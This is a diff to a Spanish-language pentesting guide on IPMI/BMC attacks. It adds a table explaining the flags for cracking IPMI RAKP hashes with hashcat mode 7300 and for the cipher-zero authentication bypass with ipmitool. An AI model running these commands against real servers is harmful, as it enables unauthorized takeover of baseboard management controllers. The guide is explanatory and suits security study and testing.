@@ -38,6 +38,14 @@ msf> run
 # Obtienes algo tipo  usuario:hash  → crackéalo con hashcat (modo 7300)
 hashcat -m 7300 ipmi_hash.txt /usr/share/wordlists/rockyou.txt
 ```
+
+**Opciones:**
+
+| Opción | Origen | Qué hace |
+|--------|--------|----------|
+| `hashcat -m 7300` | *mode* | tipo de hash = IPMI2 RAKP HMAC-SHA1 |
+| `ipmitool -I lanplus` | *interface* | usa IPMI 2.0 por red |
+| `-C 0` | *cipher* | cipher suite 0 (el bypass de autenticación) |
 > Este es el vector clave de IPMI: hash sin auth → crackeo offline → credenciales válidas del BMC.
 
 ## 4. Cipher Zero (bypass de autenticación)
